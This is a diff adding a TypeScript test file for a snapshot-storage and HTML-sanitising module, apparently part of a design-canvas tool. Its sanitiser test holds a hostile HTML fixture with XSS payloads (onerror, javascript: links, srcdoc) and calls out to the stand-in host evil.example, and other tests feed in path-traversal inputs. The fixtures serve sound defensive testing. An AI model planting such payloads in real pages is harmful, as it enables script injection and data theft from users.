@@ -1,0 +1,224 @@
+import fs from 'node:fs/promises';
+import http from 'node:http';
+import type { AddressInfo } from 'node:net';
+import os from 'node:os';
+import path from 'node:path';
+import { afterEach, beforeEach, describe, expect, it } from 'vitest';
+import { disarmedSnapshot, SnapshotFiles, serveSnapshot, snapshotCsp, snapshotKey, snapshotsOn } from './snapshots.ts';
+
+let root: string;
+let clock: number;
+let files: SnapshotFiles;
+
+const upload = (html: string, page = '/shop', width = 1280) => ({ page, width, html, scrollY: 0 });
+
+beforeEach(async () => {
+  root = await fs.mkdtemp(path.join(os.tmpdir(), 'canvas-snapshots-'));
+  clock = 1000;
+  files = new SnapshotFiles(root, { on: true, now: () => clock++ });
+});
+
+afterEach(() => fs.rm(root, { recursive: true, force: true }));
+
+describe('SnapshotFiles', () => {
+  it('keeps one per page and width in .canvas/snapshots, out of git, replacing the last', async () => {
+    expect(await files.list()).toEqual([]);
+    const first = await files.write(upload('<p>one</p>'));
+    const again = await files.write(upload('<p>two</p>', '/shop#reviews'));
+    expect(again).toEqual({ id: first.id, page: '/shop', width: 1280, takenAt: 1001, scrollY: 0 });
+    expect(again.id).toBe(snapshotKey('/shop', 1280));
+    expect(await files.read(again.id)).toBe('<p>two</p>');
+    const mobile = await files.write(upload('<p>small</p>', '/shop', 390));
+    expect(mobile.id).not.toBe(again.id);
+    expect(await files.list()).toEqual([mobile, again]);
+    expect(await fs.readFile(path.join(root, '.canvas/.gitignore'), 'utf8')).toMatch(/^snapshots\/$/m);
+  });
+
+  it('names its files after a hash, whatever the page', async () => {
+    const odd = await files.write(upload('<p>x</p>', '/../../board.json?a=b'));
+    expect(odd.id).toMatch(/^s[0-9a-f]{32}$/);
+    await expect(files.read('../board')).rejects.toThrow();
+  });
+
+  it("keeps none on a canvas that doesn't keep them", async () => {
+    await files.write(upload('<p>left from before</p>'));
+    const off = new SnapshotFiles(root, { on: false });
+    await expect(off.write(upload('<p>x</p>'))).rejects.toThrow(/no snapshots/);
+    // Nor does it show what an earlier canvas kept.
+    expect(await off.list()).toEqual([]);
+    expect(await off.read(snapshotKey('/shop', 1280))).toBeNull();
+  });
+
+  it("passes over notes that are damaged, or don't match their name", async () => {
+    const kept = await files.write(upload('<p>one</p>'));
+    const dir = path.join(root, '.canvas/snapshots');
+    await fs.writeFile(path.join(dir, 'sbad.json'), 'not json');
+    const other = { ...kept, id: 'sother' };
+    await fs.writeFile(path.join(dir, 'sother.json'), JSON.stringify(other));
+    expect((await files.list()).map((s) => s.id)).toEqual([kept.id]);
+  });
+
+  it("won't read through a link", async () => {
+    await fs.writeFile(path.join(root, 'secret.html'), 'secret');
+    await fs.mkdir(path.join(root, '.canvas/snapshots'), { recursive: true });
+    await fs.symlink(path.join(root, 'secret.html'), path.join(root, '.canvas/snapshots/s1.html'));
+    expect(await files.read('s1')).toBeNull();
+  });
+
+  it('lets the oldest go when they would take too much room, never the one just taken', async () => {
+    const small = new SnapshotFiles(root, { on: true, now: () => clock++, maxTotal: 25 });
+    const old = await small.write(upload('x'.repeat(10), '/old'));
+    const mid = await small.write(upload('x'.repeat(10), '/mid'));
+    const next = await small.write(upload('x'.repeat(10), '/new'));
+    expect((await small.list()).map((s) => s.id)).toEqual([next.id, mid.id]);
+    expect(await small.read(old.id)).toBeNull();
+    const huge = await small.write(upload('x'.repeat(100), '/huge'));
+    expect((await small.list()).map((s) => s.id)).toEqual([huge.id]);
+  });
+
+  it("refuses to replace a snapshot while the app isn't answering: what a page shows then is its broken state", async () => {
+    let up = true;
+    const guarded = new SnapshotFiles(root, { on: true, now: () => clock++, appUp: async () => up });
+    const good = await guarded.write(upload('<h1>Good</h1>'));
+    up = false;
+    await expect(guarded.write(upload('<h1>Network error</h1>'))).rejects.toThrow(/isn't running/);
+    expect(await guarded.read(good.id)).toBe('<h1>Good</h1>');
+  });
+
+  it('keeps no more than so many, the oldest going first', async () => {
+    const few = new SnapshotFiles(root, { on: true, now: () => clock++, maxCount: 3 });
+    const made = [];
+    for (const p of ['/a', '/b', '/c', '/d', '/e']) made.push(await few.write(upload('<p>x</p>', p)));
+    expect((await few.list()).map((s) => s.page)).toEqual(['/e', '/d', '/c']);
+    expect(await few.read(made[0].id)).toBeNull();
+    // On disk too, counted by its files, not by its notes.
+    const names = await fs.readdir(path.join(root, '.canvas/snapshots'));
+    expect(names.filter((n) => n.endsWith('.html'))).toHaveLength(3);
+  });
+
+  it('counts and removes a snapshot whose notes are damaged or missing', async () => {
+    const dir = path.join(root, '.canvas/snapshots');
+    await fs.mkdir(dir, { recursive: true });
+    await fs.writeFile(path.join(dir, 'sdamaged.html'), 'x'.repeat(30));
+    await fs.writeFile(path.join(dir, 'sdamaged.json'), 'not json');
+    await fs.writeFile(path.join(dir, 'snonotes.html'), 'x'.repeat(30));
+    const fresh = new SnapshotFiles(root, { on: true, now: () => clock++ });
+    await fresh.write(upload('<p>x</p>'));
+    const names = await fs.readdir(dir);
+    expect(names.filter((n) => n.startsWith('sdamaged') || n.startsWith('snonotes'))).toEqual([]);
+  });
+
+  it('prunes those no screen on the board would show', async () => {
+    const kept = await files.write(upload('<p>a</p>', '/'));
+    const gone = await files.write(upload('<p>b</p>', '/gone'));
+    await files.prune(snapshotsOn({ frames: [{ id: 'f1', path: '/#top', device: 'Laptop' }] }) ?? new Set());
+    expect((await files.list()).map((s) => s.id)).toEqual([kept.id]);
+    expect(await files.read(gone.id)).toBeNull();
+  });
+});
+
+describe('SnapshotFiles beside another canvas, or someone deleting by hand', () => {
+  const htmlOnDisk = async () =>
+    (await fs.readdir(path.join(root, '.canvas/snapshots'))).filter((n) => n.endsWith('.html')).length;
+
+  it('holds the cap with two canvases on one project', async () => {
+    const a = new SnapshotFiles(root, { on: true, now: () => clock++, maxCount: 3 });
+    const b = new SnapshotFiles(root, { on: true, now: () => clock++, maxCount: 3 });
+    await a.list();
+    await b.list();
+    for (const p of ['/a', '/b', '/c']) await a.write(upload(`<p>${p}</p>`, p));
+    for (const p of ['/d', '/e', '/f']) await b.write(upload(`<p>${p}</p>`, p));
+    expect(await htmlOnDisk()).toBe(3);
+    expect((await a.list()).map((i) => i.page)).toEqual(['/f', '/e', '/d']);
+  });
+
+  it('stops listing one whose files were deleted by hand, and its notes go too', async () => {
+    const one = await files.write(upload('<p>one</p>', '/one'));
+    const two = await files.write(upload('<p>two</p>', '/two'));
+    await fs.rm(path.join(root, '.canvas/snapshots', `${one.id}.html`));
+    expect((await files.list()).map((i) => i.id)).toEqual([two.id]);
+    await expect(fs.access(path.join(root, '.canvas/snapshots', `${one.id}.json`))).rejects.toThrow();
+  });
+
+  it('prunes nothing on a canvas that keeps none', async () => {
+    const kept = await files.write(upload('<p>one</p>'));
+    await new SnapshotFiles(root, { on: false }).prune(new Set());
+    expect(await files.read(kept.id)).toBe('<p>one</p>');
+  });
+});
+
+describe('snapshotsOn', () => {
+  it('reads what a saved board would show, and nothing from no board', () => {
+    const board = { frames: [{ path: '/a', device: 'Mobile' }, { path: 3 }, null] };
+    expect(snapshotsOn(board)).toEqual(new Set([snapshotKey('/a', 390)]));
+    expect(snapshotsOn(null)).toBeNull();
+    expect(snapshotsOn({ frames: 'no' })).toBeNull();
+  });
+});
+
+describe('disarmedSnapshot', () => {
+  const hostile = `<!doctype html><html><head>
+    <base href="https://evil.example/">
+    <meta http-equiv="refresh" content="0;url=https://evil.example/?leak">
+    <link rel="prerender" href="https://evil.example/">
+    <script>fetch('https://evil.example')</script></head>
+    <body onload="steal()"><img src="x" onerror="steal()">
+    <a href="javascript:steal()">js</a><a href="https://evil.example/">out</a>
+    <svg><a xlink:href="https://evil.example/"><text>svg</text></a><animate attributeName="href" to="javascript:steal()"/></svg>
+    <iframe srcdoc="<script>steal()</script>"></iframe>
+    <form action="https://evil.example/"><button formaction="javascript:steal()">go</button></form>
+    <template shadowrootmode="open"><script>steal()</script><img onerror="steal()"></template>
+    </body></html>`;
+
+  it('leaves nothing in it that runs, navigates or fetches by itself, and no link that goes anywhere', () => {
+    const out = disarmedSnapshot(hostile);
+    // What's turned off is kept, renamed, as an attribute nothing reads.
+    const live = out.replace(/ (xlink:)?data-off-[\w-]+="[^"]*"/g, '');
+    expect(live).not.toMatch(/<script|onload=|onerror=|javascript:|http-equiv=|prerender|<iframe|srcdoc/i);
+    expect(live).not.toMatch(/<(a|base|area)[^>]* href=/);
+    expect(out).toContain('<a data-off-href="https://evil.example/">out</a>');
+  });
+
+  it('shows a page too deep to check as a notice, not as itself, and calls it a snapshot', () => {
+    const out = disarmedSnapshot('<div>'.repeat(50_000));
+    expect(out).toContain('This snapshot couldn’t be shown');
+  });
+
+  it('takes out <noscript>, which the parser reads as text but a frame without scripts reads as markup', () => {
+    const out = disarmedSnapshot(
+      '<p>a</p><noscript><img src=x onerror=alert(1)><meta http-equiv=refresh content=0></noscript>',
+    );
+    expect(out).not.toMatch(/noscript|onerror|refresh/);
+  });
+});
+
+describe('serveSnapshot', () => {
+  let server: http.Server;
+  let base: string;
+
+  beforeEach(async () => {
+    server = http.createServer((req, res) => void serveSnapshot(files, req.url ?? '/', res, 'http://localhost:4401'));
+    await new Promise<void>((resolve) => server.listen(0, '127.0.0.1', resolve));
+    base = `http://127.0.0.1:${(server.address() as AddressInfo).port}`;
+  });
+
+  afterEach(() => new Promise<void>((resolve) => server.close(() => resolve())));
+
+  it('serves a snapshot disarmed, under a policy that lets nothing run', async () => {
+    const { id } = await files.write(upload('<p onclick="x()">hi</p><script>1</script>'));
+    const res = await fetch(`${base}/__canvas-snapshot/${id}?v=1`);
+    expect(res.status).toBe(200);
+    const csp = res.headers.get('content-security-policy') ?? '';
+    expect(csp).toBe(snapshotCsp('http://localhost:4401'));
+    expect(csp).toContain("script-src 'none'");
+    expect(csp).toMatch(/(^|; )sandbox($|;)/);
+    const body = await res.text();
+    expect(body).toContain('<p>hi</p>');
+    expect(body).not.toMatch(/<script|onclick/);
+  });
+
+  it("says there's none for a screen without one, or an address that isn't a screen's", async () => {
+    expect((await fetch(`${base}/__canvas-snapshot/nope`)).status).toBe(404);
+    expect((await fetch(`${base}/__canvas-snapshot/..%2Fboard`)).status).toBe(404);
+  });
+});
